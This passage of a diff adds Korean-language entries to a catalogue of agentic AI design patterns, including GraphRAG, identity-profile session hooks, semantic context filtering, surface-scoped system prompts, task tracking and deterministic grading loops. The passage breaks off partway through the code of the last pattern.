+    A --> E[Query Decomposition]
+    D --> F[Typed Retrieval]
+    E --> F
+    F --> G[Parallel Sub-question Search]
+    G --> H[Evidence Merge + Reasoning]
+```
+
+### Problem
+
+private 또는 domain 특화 corpus에 대한 복잡한 QA는 flat chunk retrieval보다 많은 구조가 필요하지만, 단순한 GraphRAG도 예측 가능한 방식으로 실패한다. entity, relation, keyword, summary node가 검색에서 경쟁해 retrieval이 너무 넓고, planner는 graph에 어떤 type이 있는지 모른 채 질문을 나눈다. 새 corpus마다 ontology 수작업이 필요하고, 큰 graph는 상위 추상화가 없어 탐색이 어렵다. 핵심 문제는 구축, retrieval, reasoning이 domain에 대해 서로 다른 가정을 쓰는 불일치이다.
+
+### Solution
+
+schema를 추출 힌트가 아닌 GraphRAG pipeline 전체의 제어 면으로 다룬다. 같은 schema로 seed entity type, relation, attribute를 정의해 graph 구축을 제한하고, 새 domain에 필요한 high-confidence type 추가를 schema evolution으로 허용한다. keyword나 community 계층을 만들어 추상화 단위로 이동할 수 있게 한다. agent가 같은 schema로 질문을 sub-question과 관련 node, relation, attribute type으로 분해한다. 그 type으로 retrieval을 필터링하거나 가중한 뒤, sub-question을 병렬 검색하고 triple과 chunk evidence를 합쳐 최종 reasoning을 한다.
+
+### When to use
+
+- private 또는 domain 특화 knowledge에 대한 multi-hop 질문
+- flat chunk retrieval이 관련 없는 context를 너무 많이 반환함
+- domain ontology가 type을 미리 정의할 만큼 안정적임
+
+### Avoid when
+
+- 단순 vector search로 이미 정확도가 충분함
+- 사전 schema 설계와 지속적인 governance를 할 여력이 없음
+
+### Trade-offs: Pros
+
+- 관련 schema type으로 검색 범위를 좁혀 retrieval 정확도를 높임
+- 명시적 sub-question 계획으로 multi-hop 질문에 답하기 쉬워짐
+- 수작업 ontology보다 깔끔한 domain 이전 경로를 제공함
+- flat dense retrieval보다 해석하기 쉬운 reasoning trace를 만듦
+- 하위 evidence와 상위 community summary를 함께 쓸 수 있음
+
+### Trade-offs: Cons
+
+- 사전 schema 설계와 지속적인 governance가 필요함
+- 잘못된 schema 선택은 관련 evidence를 숨길 수 있음
+- 통제하지 않으면 schema evolution이 noisy하거나 겹치는 type을 만듦
+- 단순 vector search보다 구성 요소가 많음: extraction, graph 유지, decomposition, typed retrieval, aggregation
+- 병렬 sub-question retrieval은 coverage를 높이지만 orchestration 복잡도와 지연 편차를 키움
+
+---
+
+## Self-Identity Accumulation
+
+`self-identity-accumulation` · [View Original →](https://agentic-patterns.com/patterns/self-identity-accumulation/)
+
+> lifecycle hook으로 session 시작 시 지속적인 identity 문서를 주입하고, session 종료 시 새 user insight로 문서를 갱신함.
+
+### Diagrams & Code
+
+```mermaid
+sequenceDiagram
+    participant SessionStart
+    participant IdentityFile as WHO_AM_I.md
+    participant Agent
+    participant User
+    participant StopHook as Stop hook
+
+    Note over SessionStart: New session begins
+    SessionStart->>IdentityFile: Read profile
+    IdentityFile-->>SessionStart: Return accumulated familiarity
+    SessionStart->>Agent: Inject as context
+
+    Agent->>User: "Hello! I remember..."
+
+    Note over Agent,User: Conversation proceeds
+    User->>Agent: Work together
+    Agent->>User: Learn preferences
+
+    Note over StopHook: Turn ends
+    StopHook->>IdentityFile: Append new insights
+    IdentityFile-->>StopHook: Saved for next session
+```
+
+```python
+# SessionStart: Inject accumulated identity
+def session_start_hook():
+    profile = read_file("WHO_AM_I.md")
+    inject_context(profile)
+
+# Stop hook (side effect): append new insights to the profile
+def stop_hook(turn_payload):
+    new_insights = extract_insights(turn_payload["last_assistant_message"])
+    append_file("WHO_AM_I.md", new_insights)
+```
+
+```python
+#!/usr/bin/env python3
+import json
+from pathlib import Path
+
+whoami_path = Path.cwd() / "WHO_AM_I.md"
+
+if whoami_path.exists():
+    with open(whoami_path) as f:
+        profile = f.read()
+
+    print(json.dumps({
+        "hookSpecificOutput": {
+            "additionalContext": profile
+        }
+    }))
+```
+
+```json
+{
+  "hooks": {
+    "Stop": [
+      {
+        "hooks": [
+          {
+            "type": "command",
+            "command": "python3 .claude/hooks/update_identity.py",
+            "timeout": 60
+          }
+        ]
+      }
+    ]
+  }
+}
+```
+
+```markdown
+---
+type: familiarity
+created: 2025-01-24
+modified: 2026-01-26
+---
+
+# Who Am I
+
+This document accumulates familiarity across sessions.
+
+## Project Goals
+
+- [Evolving list of priorities, focus areas, and objectives]
+
+## Preferences
+
+- [Coding opinions, tool choices, architectural preferences]
+- [Communication style and formatting conventions]
+- [Workflow patterns and decision-making approaches]
+
+## Boundaries
+
+- [What the agent should always ask about before doing]
+- [Privacy boundaries and ethical red lines]
+```
+
+### Problem
+
+AI agent는 session 사이에 연속 기억이 없어 매 대화가 처음부터 시작한다. 그래서 user 선호, 목표, 작업 패턴을 잊고, user는 매번 context를 다시 설명해야 한다. agent는 user의 필요를 깊이 이해하지 못하고 일반적인 응답으로 돌아간다. episodic memory는 과거 경험을 저장하지만, user와의 관계에서 agent가 누구인지라는 진화하는 self-identity는 다루지 않는다.
+
+### Solution
+
+dual-hook 구조로 self-identity를 누적한다. SessionStart hook이 누적된 identity/profile을 session 시작 시 주입한다. Stop 또는 PostCompact refinement hook이 session 중 새 insight를 추출해 profile을 다듬는다. identity 문서는 WHO_AM_[I.md](http://i.md/)나 [SOUL.md](http://soul.md/) 같은 지속 파일로 시간이 지나며 진화한다. profile에는 보통 Project Goals, Preferences, Communication Style, Workflow Patterns, Boundaries를 담는다. 구현 전에 Claude Code auto memory나 Claude memory tool처럼 harness가 이미 자동화하는 기능을 확인한다.
+
+### When to use
+
+- user가 매 session마다 선호와 목표를 다시 설명함
+- agent가 같은 user와 많은 session을 함께함
+- host가 session 시작과 종료 hook을 지원함
+
+### Avoid when
+
+- agent가 한 user에 특화되지 않고 범용이어야 함
+- lifecycle hook 인프라가 없음
+- session당 token 예산에 profile이 들어가지 않음
+
+### Trade-offs: Pros
+
+- 지속적인 친숙함: agent가 session 사이에 user를 기억함
+- 관계 심화: 이해가 시간에 따라 누적됨
+- 마찰 감소: 선호를 반복 설명할 일이 줄어듦
+- 개인화된 행동: agent가 user의 스타일에 맞춤
+- 투명성: user가 identity를 보고 편집할 수 있음
+
+### Trade-offs: Cons
+
+- 오래됨 위험: 갱신하지 않으면 profile이 낡을 수 있음
+- Overfitting: agent가 한 user에 너무 특화될 수 있음
+- context 부담: profile이 매 session token을 소비함
+- 추출 noise: SessionEnd가 관련 없는 insight를 추출할 수 있음
+- hook 필요: lifecycle hook 인프라가 필요함
+
+---
+
+## Semantic Context Filtering Pattern
+
+`semantic-context-filtering` · [View Original →](https://agentic-patterns.com/patterns/semantic-context-filtering/)
+
+> 원시 데이터에서 accessibility tree나 관련 필드 같은 의미 있는 부분 또는 상호작용 가능한 부분만 추출해 LLM에 전달하는 패턴
+
+### Diagrams & Code
+
+```html
+<html>
+  <head><script src="analytics.js"></script></head>
+  <body>
+    <div class="tracking-pixel" style="display:none"></div>
+    <iframe src="ad-server.com"></iframe>
+    <nav aria-label="Navigation"><a href="/">Home</a></nav>
+    <main><button id="login-button">Login</button><input type="email" name="email" placeholder="Email" /></main>
+  </body>
+</html>
+```
+
+```json
+{
+  "interactiveElements": [
+    { "role": "link", "name": "Home", "xpath": "/html/body/nav/a[1]" },
+    { "role": "button", "name": "Login", "id": "login-button", "xpath": "/html/body/main/button" },
+    { "role": "textbox", "name": "Email", "id": "email", "xpath": "/html/body/main/input" }
+  ]
+}
+```
+
+```typescript
+// snapshot() already filters aria-hidden, display:none, ad and tracking iframes, and non-semantic divs
+const tree = await page.accessibility.snapshot({ interestingOnly: true });
+```
+
+```json
+{
+  "data": { "users": [{ "id": "123", "name": "Alice", "email": "alice@example.com",
+                        "internalFlags": ["vip", "beta_tester"],
+                        "metadata": { "created_at": "2024-01-01", "version": 42 } }] },
+  "_internal": { "requestId": "req-abc123", "latency": 45, "cache": "HIT", "debug": [] },
+  "_links": { "self": "/users", "next": "/users?page=2" }
+}
+```
+
+```typescript
+function filterAPIResponse(response: any, relevantFields: string[]) {
+  const users = response.data.users.map((user: Record<string, unknown>) =>
+    Object.fromEntries(relevantFields.filter((field) => field in user).map((field) => [field, user[field]])));
+  return { users };   // About 200 tokens instead of 2,000
+}
+```
+
+```python
+BOILERPLATE = ["COMPANY CONFIDENTIAL", "Copyright", "Table of Contents", "Legal disclaimer"]
+
+def extract_semantic_content(document: str) -> dict:
+    """Keep the named content sections; drop headers, footers, navigation, and disclaimers."""
+    return {name: remove_boilerplate(extract_section(document, name), BOILERPLATE)
+            for name in ("EXECUTIVE SUMMARY", "ANALYSIS", "CONCLUSIONS")}
+```
+
+```mermaid
+graph LR
+    A[Raw Data Source] --> B[Semantic Filter]
+    B --> D[Interactive Elements]
+    B --> E[Relevant Fields]
+    B --> F[Semantic Sections]
+    B --> C[Clean Context]
+    C --> G[LLM Processing]
+    style A fill:#f99,stroke:#333
+    style C fill:#9f9,stroke:#333
+```
+
+```typescript
+class SemanticFilter {
+  filter(data: any, domain: 'web' | 'api' | 'document'): any {
+    if (domain === 'web') return this.filterAccessibilityTree(data);
+    return domain === 'api' ? this.filterAPIResponse(data) : this.filterDocumentSections(data);
+  }
+
+  private filterAccessibilityTree(dom: any[]): any[] {   // Only interactive, visible, non-ad elements
+    return dom.filter((el) => el.interactive && !el.isHidden && !this.isAdIframe(el))
+      .map((el) => ({ role: el.role, name: el.name, xpath: el.xpath }));
+  }
+}
+```
+
+```typescript
+// Wrong: send raw data
+await llm.generate({ prompt: `Analyze this page: ${rawHTML}` });
+
+// Right: filter first
+const filtered = semanticFilter.filter(rawHTML, 'web');
+await llm.generate({ prompt: `Analyze this page: ${JSON.stringify(filtered)}` });
+```
+
+### Problem
+
+원시 데이터 소스는 LLM이 효과적으로 소비하기에 너무 장황하고 노이즈가 많음. 전체 표현에는 보이지 않는 요소, 구현 세부 사항, 무관한 정보가 포함되어 컨텍스트를 부풀리고 추론을 혼란시킴. boilerplate 탐지 연구(Kohlschütter et al., WSDM 2010)에 따르면 웹 페이지 콘텐츠의 상당 부분이 내비게이션, 템플릿, 광고 등 페이지 고유 신호가 없는 boilerplate임. 그 결과 토큰 폭증, 낮은 신호 대 잡음비와 환각, 느린 추론이 발생하며, 웹 스크래핑, API 응답, 문서 처리, 코드 분석 전반에서 나타남.
+
+### Solution
+
+원시 데이터에서 의미 있는 요소, 상호작용 가능한 요소, 관련 요소만 추출함. LLM에는 추론에 중요한 것만 담은 깨끗한 표현을 제공함. 핵심 원칙은 원시 데이터 대신 의미적 추상화를 LLM에 보내는 것임. 예시로 브라우저에서는 HTML(10,000+ 토큰) 대신 accessibility tree(100-200 토큰)를, API 응답에서는 관련 필드만(2,000 대신 약 200 토큰), 문서에서는 이름 있는 콘텐츠 섹션만(원본의 약 20%) 사용함. Puppeteer와 Playwright accessibility tree, LangChain과 LlamaIndex의 semantic chunking, Aider의 AST 기반 repo-map 같은 프로덕션 시스템이 이 방식을 사용함.
+
+### When to use
+
+- 원시 HTML, API 응답, 문서가 컨텍스트나 비용 예산을 넘는 경우
+- boilerplate와 노이즈가 모델의 추론을 혼란시키는 경우
+- 에이전트가 원본 소스로 다시 매핑되어야 하는 요소에 대해 동작하는 경우
+
+### Avoid when
+
+- 소스 데이터가 이미 간결하고 관련성이 높은 경우
+- 필터가 제거할 수 있는 숨김 콘텐츠나 동적 콘텐츠가 작업에 필수인 경우
+
+### Trade-offs: Pros
+
+- 큰 토큰 절감: 필터링한 표현은 보통 원본보다 한 자릿수 이상 작음
+- 더 나은 LLM 추론과 높은 신뢰성: 모델이 신호에 집중하고 혼란과 환각이 줄어듦
+- 비용 절감과 빠른 추론: 토큰이 적어 처리 비용이 낮고 속도가 빠름
+
+### Trade-offs: Cons
+
+- 필터 복잡성: 사용 사례별로 맞춘 필터 로직을 만들고 유지해야 함
+- 정보 손실: 필터가 중요한 요소나 컨텍스트를 제거할 수 있음
+- 매핑 부담: 필터링 결과와 원본의 참조를 추적하고, 필터를 데이터 스키마와 함께 버전 관리해야 함
+
+---
+
+## Session-Scoped Context Runtime for Agent Tools
+
+`session-scoped-context-runtime-for-agent-tools` · [View Original →](https://agentic-patterns.com/patterns/session-scoped-context-runtime-for-agent-tools/)
+
+> 구조화된 읽기를 캐시하고 도구 출력을 정규화하는 context runtime을 중간에 두어, 세션이 원시 토큰을 반복하는 대신 압축된 표현을 재사용하게 하는 패턴.
+
+### Diagrams & Code
+
+```javascript
+on_tool_read(path, mode):
+  if cache_valid(path): return cache_entry(path, mode)
+  ast_or_text = load_and_parse(path)
+  projected = project(ast_or_text, mode)  // map | signatures | diff | ...
+  store_cache(path, mode, projected)
+  return projected
+```
+
+### Problem
+
+coding agent는 한 세션에서 같은 파일과 명령 출력을 여러 번 읽음. 매 단계마다 보통 전체 텍스트를 모델 context에 붙여 넣음. 그래서 원본 artifact가 바뀌지 않아도 반복과 장황함에 따라 비용과 지연이 증가함.
+
+### Solution
+
+agent 옆에 context runtime(보통 MCP server)을 두고, workspace 상태가 모델에 들어가는 방식을 이 runtime이 담당함. 읽기 작업은 값싼 재검증(예: file mtime)과 함께 캐시하여, 같은 읽기에는 전체 payload 대신 압축된 참조를 반환함. 구조화된 읽기 모드(dependency map, signature, diff, 작업별 발췌 등)를 제공하여 agent가 다음 결정에 필요한 가장 작은 표현을 요청하게 함. shell과 search 결과는 패턴이 안정적인 곳(예: 흔한 git, package-manager 출력)에서 압축 adapter를 거치도록 도구 채널을 정규화함. runtime은 IDE/host와 모델 사이에 위치하며, 압축되고 타입이 있는 context를 반환하고 세션에서 이미 hot한 내용을 기록함. reference 구현 lean-ctx는 세션 범위를 넘어 세션 memory와 project knowledge graph를 채팅 간에 유지하고, .ctxpkg 패키지로 내보내며, path 권한, content filter, context budget을 적용하므로 session-scoped cache를 가진 workspace 수준 context layer로 볼 것.
+
+### When to use
+
+- coding agent가 한 세션에서 같은 파일과 명령 출력을 여러 번 읽는 경우
+- 반복되는 원시 도구 출력이 비용과 지연을 키우는 경우
+- host가 도구를 MCP server로 라우팅할 수 있는 경우
+
+### Avoid when
+
+- 반복 읽기가 적은 짧은 세션
+- agent가 runtime을 일관되게 사용하도록 지정할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 반복 탐색에서 중복 토큰 감소
+- structure-first context를 강제하기 쉬움
+- workspace 밖으로 나가는 내용에 대한 정책을 중앙화 가능
+
+### Trade-offs: Cons
+
+- 구성 요소 추가와 정확성 책임 증가(cache staleness, mode 선택 버그)
+- host 통합 작업 필요
+- agent가 runtime을 일관되게 쓰지 않으면 기본 도구와 동작이 달라짐
+- 증거 한계: 공개 구현은 작성자 본인 저장소(3.9k stars)뿐이며 독립적 production 도입은 검증되지 않았으므로, 압축 효과는 직접 측정 전까지 vendor 보고값으로 볼 것
+
+---
+
+## Surface-Scoped System Prompt
+
+`surface-scoped-system-prompt` · [View Original →](https://agentic-patterns.com/patterns/surface-scoped-system-prompt/)
+
+> 호출 surface마다 system prompt 하나를 두고 실행 시점에 선택함. interactive 세션, headless 실행, task mode가 각각 자기 surface용 지시를 받음.
+
+### Diagrams & Code
+
+```javascript
+launch(surface, model):
+    prompt = PROMPTS[surface]          // a document, not a branch
+    tools  = TOOLS[surface] or TOOLS.default
+    return session(prompt, tools, model)
+```
+
+### Problem
+
+coding agent는 보통 interactive 터미널 세션, CI의 headless `-p`/`exec` 호출, SDK 임베딩, 플래그로 고르는 "work"나 "research" 모드 등 여러 입구로 접근함. system prompt 하나가 이 모두를 맡으면 지시끼리 서로 반대 방향으로 당김. interactive prompt의 짧게 답하기, 되돌릴 수 없는 작업 전 묻기, 터미널 서식 지시는 headless 실행에서 통하지 않고, 확인을 기다리는 tool은 안전장치가 아닌 멈춤이 됨. prompt 안에 "비대화형이면…" 같은 조건문을 넣는 해결책은 첫 prompt 안에 두 번째 prompt를 키우고, 모델에게 자신과 무관한 지시를 피해 가게 만듦.
+
+### Solution
+
+harness가 실행 시점에 정한 호출 surface에 따라, 모델이 무엇을 보기 전에 system prompt를 조립함. surface마다 자기 prompt 문서와 선택적으로 자기 tool set을 받음. 모델이 자기 상황을 추론할 필요 없음, harness가 이미 앎. Claude Code는 entrypoint(`cc_entrypoint=cli` 대 `cc_entrypoint=sdk-cli`)에 따라 prompt, identity 문장, tool schema를 바꾸고 터미널 전제 tool을 뺌. MiniMax Code의 `mcode`는 `assets/agents/_v2/*/SYSTEM.md.hbs` 아래 Handlebars 템플릿 3개를 두고 `--prompt-mode`(`tui`, `coding`, `work`)로 하나를 고름. 이 경우 tool set은 같고, surface가 바꾸는 것은 agent가 만들 결과물에 대한 지시임.
+
+### When to use
+
+- harness가 interactive와 headless 또는 CI 양쪽으로 실행됨
+- 일부 tool은 사람이 답할 수 있을 때만 의미가 있음
+- 형식, 속도, 질문하기에 대한 지시가 surface마다 다름
+
+### Avoid when
+
+- entrypoint가 하나이고 agent 실행 방식도 하나뿐임
+- prompt 문서를 2개 이상 유지할 사람이 없음
+- 차이가 조건문 한 줄로 충분할 만큼 작음
+
+### Trade-offs: Pros
+
+- 각 surface가 자기에게 맞는 지시를 받음
+- 모델이 해석할 조건 로직이 없음
+- headless tool surface를 명목상 금지가 아닌 실제로 더 작게 만들 수 있음
+- CI와 로컬의 동작 차이가 수수께끼가 아닌 읽을 수 있는 diff가 됨
+
+### Trade-offs: Cons
+
+- N개 prompt를 동기화해야 하고, 서로 어긋나도 티가 안 남(interactive prompt에서 강화한 안전 규칙을 headless에서 빠뜨릴 수 있음)
+- prompt-prefix 캐싱이 surface별로 쪼개짐
+- 평가 매트릭스가 늘어남, surface마다 따로 테스트해야 함
+- 공유 레이어를 미리 만들지 않으면 나중에 추가한 surface가 아무것도 물려받지 못함
+
+---
+
+## Working Memory via Task Tracking
+
+`working-memory-via-todos` · [View Original →](https://agentic-patterns.com/patterns/working-memory-via-todos/)
+
+> 세션 동안 상태, 차단 요소, 다음 단계를 담은 명시적 작업 목록을 유지해 에이전트와 사용자가 진행 상황을 추적함.
+
+### Diagrams & Code
+
+```mermaid
+stateDiagram-v2
+    [*] --> Pending: Task identified
+    Pending --> InProgress: Started
+    InProgress --> Completed: Finished
+    InProgress --> Blocked: Dependency wait
+    Blocked --> InProgress: Dependency resolved
+    Completed --> [*]
+
+    note right of Pending
+        Create via task tool
+        with clear subject
+    end note
+
+    note right of InProgress
+        Update status to
+        track progress
+    end note
+
+    note right of Blocked
+        Document blocking
+        relationships
+    end note
+```
+
+```text
+1. User: "Add OAuth login and fix the search bug"
+2. Agent creates 2 tasks with the task-tracking tool
+3. Agent marks OAuth task in_progress, starts work
+4. Agent realizes OAuth needs database schema change
+5. Agent blocks OAuth task, creates schema task
+6. Agent completes schema, unblocks OAuth
+7. Agent completes OAuth, moves to search bug
+8. Agent completes search, marks all done
+```
+
+### Problem
+
+복잡한 다단계 작업에서 AI 에이전트는 대기, 진행 중, 완료 작업을 놓친다. 의존성으로 막힌 작업, 실행할 검증 단계, 컨텍스트 전환 후 다음 행동도 잊는다. 그 결과 중복 작업, 잊힌 작업, 혼란스러운 사용자가 생긴다.
+
+### Solution
+
+세션 작업 추적 도구(Claude Code의 TaskCreate, TaskGet, TaskUpdate, TaskList, 이전 버전은 TodoWrite)로 세션 내내 명시적 작업 기억을 유지한다. 작업 상태(pending, in_progress, completed), 차단 관계, 검증 단계, 다음 행동을 추적한다. 작업을 발견하면 바로 만들고, 시작할 때 in_progress로 바꾸며, in_progress 작업은 한 번에 하나만 둔다. 의존성은 blocks/blockedBy로 기록하고, 정말 끝났을 때만 completed로 표시한다. Claude Code v2.1.268부터 todo 도구는 opt-in(CLAUDE_CODE_ENABLE_TODO_TOOLS=1)이지만, 작업 상태를 외부화하는 방식은 여전히 권장됨.
+
+### When to use
+
+- 의존성이 있는 복잡한 다단계 작업
+- 컨텍스트 전환 후 에이전트가 작업을 잊거나 반복함
+- 한 세션에서 여러 작업 흐름이 함께 진행됨
+
+### Avoid when
+
+- 단순한 한 단계 작업
+- 몇 초 안에 끝나는 작업이나 짧은 질문
+
+### Trade-offs: Pros
+
+- 에이전트와 사용자 모두를 위한 명시적 세션 상태
+- 의존성 추적으로 막힌 작업 방지
+- 진행 상황이 보여 신뢰가 생김
+- 컨텍스트 창 전환 후에도 유지됨
+- 사용자의 'X는 어떻게 됐어?' 질문이 줄어듦
+
+### Trade-offs: Cons
+
+- 단순 작업에는 부담
+- 유지하려면 규율이 필요함
+- 과하게 쓰면 어수선해짐
+- 빠른 일회성 작업에는 관료적으로 느껴질 수 있음
+
 # Feedback Loops (피드백 루프)
 
-패턴 13개
+패턴 17개
 
 ---
 
@@ -1711,9 +2882,253 @@ for attempt in range(max_iters):
 
 ---
 
+---
+
+## Deterministic Grader in the Loop
+
+`deterministic-grader-in-the-loop` · [View Original →](https://agentic-patterns.com/patterns/deterministic-grader-in-the-loop/)
+
+> 에이전트 자기 검토 루프의 LLM-as-judge를 결정적 채점기로 바꾼다. 채점기는 각 하위 점수의 원시 개수를 돌려주어 에이전트가 고칠 구체적 대상을 얻음.
+
+### Diagrams & Code
+
+```javascript
+draft = generate()
+loop until score >= threshold or budget exhausted:
+    report = score(draft)          // deterministic, decomposed
+    worst  = argmax(report.counts) // e.g. {"hype": 5, "em_dash": 9, "specifics": 0}
+    draft  = revise(draft, target=worst)
+```
+
+```mermaid
+graph TD
+    A[Generate draft] --> B[Deterministic scorer]
+    B --> C{Score >= threshold?}
+    C -- No --> D[Read highest offending count]
+    D --> E[Revise that specific feature]
+    E --> B
+    C -- Yes --> F[Ship / commit]
+```
+
+### Problem
+
+텍스트를 만드는 에이전트는 내보내기 전에 그 텍스트를 판단해야 한다. 기본 선택은 LLM-as-judge나 기성 분류기인데, 둘 다 판정이 실행 가능하지 않고 재현되지 않는다. '87% likely AI-generated' 같은 숫자에는 다음 행동이 없고, LLM judge는 실행마다, 모델 버전마다 점수가 달라 파이프라인 게이트나 테스트에 쓸 수 없다. 피드백에 기울기가 없어 루프가 멈춘다.
+
+### Solution
+
+judge 대신 결정적 채점기를 루프에 넣는다. 채점기는 관찰 가능하고 열거된 특징을 세고, 총점뿐 아니라 각 하위 점수 옆에 원시 개수를 돌려준다. 채점기는 결정적이고, 이름 붙은 하위 점수로 분해되며, 로컬에서 무료로 돌고, 저자 판정이 아닌 스타일 측정만 보고한다. 에이전트는 점수가 기준 이상이 되거나 예산이 다할 때까지 채점하고, 가장 큰 위반 개수를 찾아 그 특징만 고친다. '"hype": 5'는 단어 다섯 개를 지우라고 알려 주지만 '87% likely AI'는 아무것도 알려 주지 않음. 이는 코딩 에이전트가 linter, type checker, 실패 테스트에서 얻는 피드백과 같은 형태임.
+
+### When to use
+
+- 에이전트가 출력을 내보내기 전에 자기 출력의 품질 속성을 판단해야 함
+- 같은 입력에 항상 같은 판정이 필요함
+- 판정을 테스트나 CI 게이트에서 assert하고 싶음
+
+### Avoid when
+
+- 품질 속성이 실제로 의미 판단을 요구함(사실 정확성, 대상에 맞는 어조)
+- '좋음'의 관찰 가능한 특징을 열거할 방법이 없음
+
+### Trade-offs: Pros
+
+- 재현 가능: 테스트에서 assert하고 CI 게이트로 쓰며 실행 간, 시간 간 비교 가능
+- 실행 가능: 바꿀 대상을 구체적으로 짚어 수정 루프에 기울기를 줌
+- 저렴하고 오프라인: 토큰 비용과 지연이 없어 매 반복마다 실행 가능
+- 감사 가능: 누구나 규칙을 읽고 명시적으로 반대할 수 있음
+
+### Trade-offs: Cons
+
+- 세기로 정한 것만 측정함. 열거한 특징 밖의 실패에는 눈이 멂
+- Goodhart 위험이 실제로 직접 있음. 반복 횟수를 제한하고 기준을 최대치보다 충분히 낮게 둘 것
+- 해석하려면 보정용 코퍼스가 필요해 초기 작업이 듦
+- 의미, 진실, 대상 적합성은 말해 주지 않음. 최고 점수도 쓸모없는 글일 수 있음
+- 관례가 바뀌면 규칙을 유지 보수해야 함
+
+---
+
+## Incident-to-Eval Synthesis
+
+`incident-to-eval-synthesis` · [View Original →](https://agentic-patterns.com/patterns/incident-to-eval-synthesis/)
+
+> 각 프로덕션 인시던트를 pass/fail 기준이 있는 실행 가능한 eval 케이스로 바꾸고, 이후 릴리스를 그 케이스로 게이트함.
+
+### Diagrams & Code
+
+```javascript
+incident = ingest_incident(ticket_id)
+case = build_eval_case(
+  prompt=redact(incident.prompt),
+  tools=incident.tool_trace,
+  expected=define_acceptance_criteria(incident)
+)
+
+suite.add(case, labels=["incident", incident.severity])
+if not suite.run(candidate_policy).pass(case.id):
+    block_release(candidate_policy)
+```
+
+### Problem
+
+많은 팀이 에이전트 평가를 돌리지만, eval 스위트는 프로덕션의 실제 실패에서 멀어진다. 인시던트는 운영상 해결되지만 정확한 실패 방식이 지속적인 회귀 테스트로 바뀌는 일은 드물다. 그 결과 인시던트가 반복되고 낡은 벤치마크 세트로 잘못된 확신이 생긴다.
+
+### Solution
+
+모든 프로덕션 인시던트를 하나 이상의 실행 가능한 eval 케이스로 바꾸고, 이후 변경을 그 케이스로 게이트한다. 입력, 컨텍스트, 도구 trace, 출력, 영향 같은 인시던트 산출물을 수집한다. 민감 데이터를 정규화하고 최소 재현 시나리오를 만든 뒤, 기대 동작을 객관적 pass/fail 기준으로 적는다. 케이스를 severity와 owner 메타데이터와 함께 평가 코퍼스에 넣고, CI와 릴리스 게이트에서 실행한다. 처음에는 P0 인시던트만 릴리스를 막고 P1/P2는 경고로 둔다.
+
+### When to use
+
+- 운영상 해결한 뒤에도 프로덕션 인시던트가 재발함
+- eval 스위트가 프로덕션에서 본 실패와 멀어짐
+- 입력, 도구 trace, 출력 같은 인시던트 산출물을 수집할 수 있음
+
+### Avoid when
+
+- 프로덕션 트래픽이나 인시던트 이력이 아직 없음
+- 인시던트 데이터를 안전하게 수집하거나 가릴 수 없음
+- 팀이 인시던트마다 분류 부담을 감당할 수 없음
+
+### Trade-offs: Pros
+
+- eval을 실제 위험에 맞춤
+- 운영 학습이 시간이 지날수록 쌓임
+
+### Trade-offs: Cons
+
+- 분류 부담이 늘어남
+- 인시던트 데이터 수집에 규율이 필요함
+
+---
+
+## Iterative Prompt & Skill Refinement
+
+`iterative-prompt-skill-refinement` · [View Original →](https://agentic-patterns.com/patterns/iterative-prompt-skill-refinement/)
+
+> 피드백 채널, 편집 가능한 프롬프트 문서, 로그 기반 스킬 수정, 사용량 대시보드를 결합해 에이전트 프롬프트와 스킬을 지속적으로 개선함.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[Workflow Runs] --> B[Feedback Channel: #ai]
+    A --> C[Owner Edits Prompts]
+    A --> D[Datadog Logs → Claude]
+    A --> E[Dashboards: Metrics]
+
+    B --> F[Identify Issues]
+    C --> F
+    D --> F
+    E --> F
+
+    F --> G[Update Prompts/Skills]
+    G --> A
+
+    style B fill:#e8f5e9,stroke:#388e3c,stroke-width:2px
+    style E fill:#e3f2fd,stroke:#1976d2,stroke-width:2px
+```
+
+```python
+# After each workflow run, include link
+workflow_result = {
+    "output": "...",
+    "prompt_link": "https://notion.so/prompt-abc123"
+}
+```
+
+### Problem
+
+에이전트 사용은 프롬프트, 스킬, 도구의 빈틈을 드러낸다. 하지만 이를 체계적으로 개선하는 방법이 필요하다. 워크플로가 실패하거나 최적이 아니게 동작하면 피드백을 수집하고 반복할 여러 메커니즘이 필요하다. 단일 방법으로는 부족하며 다각적인 개선 전략이 필요하다.
+
+### Solution
+
+서로 보완하는 여러 개선 메커니즘을 함께 운영한다. 1) 응답형 피드백(주요): 전용 내부 채널을 모니터링하고 워크플로 상호작용을 매일 훑어봄. 2) 소유자 주도 개선(보조): 프롬프트를 편집 가능한 문서(원문은 Notion)에 두고 워크플로 출력에 프롬프트 링크를 포함함. 3) Claude 보강 개선(특화): 관측 통합(원문은 MCP를 통한 Datadog)으로 실행 로그를 스킬 저장소로 가져오고, 중앙 AI 팀이 플랫폼 스킬을 관리함. 4) 대시보드 추적(정량): 워크플로 실행 빈도, 오류, 스킬 로드 횟수를 추적해 데이터 기반으로 우선순위를 정함. 이 접근은 인간 피드백이 정렬에 필수라는 RLHF 연구와 AI 보조 피드백이 규모를 가능하게 한다는 RLAIF 연구에 근거함.
+
+### When to use
+
+- 많은 내부 사용자가 에이전트 워크플로를 프로덕션에서 사용함
+- 프롬프트와 스킬이 단일 리뷰로는 잡을 수 없는 방식으로 실패함
+- 워크플로 실행, 오류, 도구 사용을 로그로 남길 수 있음
+
+### Avoid when
+
+- 워크플로가 잘 이해되어 있어 결정적 코드로 만들 수 있음
+- 피드백과 대시보드를 모니터링할 시간이 있는 사람이 없음
+
+### Trade-offs: Pros
+
+- 다층적: 각 메커니즘이 놓치는 문제를 잡음
+- 지속적: 일회성이 아니라 항상 개선함
+- 접근성: 누구나 개선에 기여 가능
+- 데이터 기반: 대시보드로 중요한 것의 우선순위를 정함
+- 스킬 공유: 중앙 팀이 플랫폼 수준 스킬을 관리 가능
+
+### Trade-offs: Cons
+
+- 만능 해법 없음: 어떤 메커니즘도 뺄 수 없음
+- 유지 부담: 관리할 시스템이 여러 개
+- 권한 복잡성: 균형 잡힌 편집 권한 필요
+- 알림 피로: 신호가 너무 많으면 압도됨
+
+---
+
+## Rendered UI Finish Gate
+
+`rendered-ui-finish-gate` · [View Original →](https://agentic-patterns.com/patterns/rendered-ui-finish-gate/)
+
+> 에이전트가 만든 인터페이스를 병합 전에 의도한 디자인 계약, 필수 상태, 상호작용 의미, 렌더링 결과와 대조해 검증함.
+
+### Diagrams & Code
+
+```javascript
+contract = read_design_contract(change)
+states = enumerate_required_states(change)
+implementation = inspect_source(change)
+rendered = render_at_viewports(change, contract.viewports)
+
+findings = []
+findings += check_tokens_and_hierarchy(implementation, contract)
+findings += check_state_coverage(implementation, states)
+findings += check_interactions(rendered, contract)
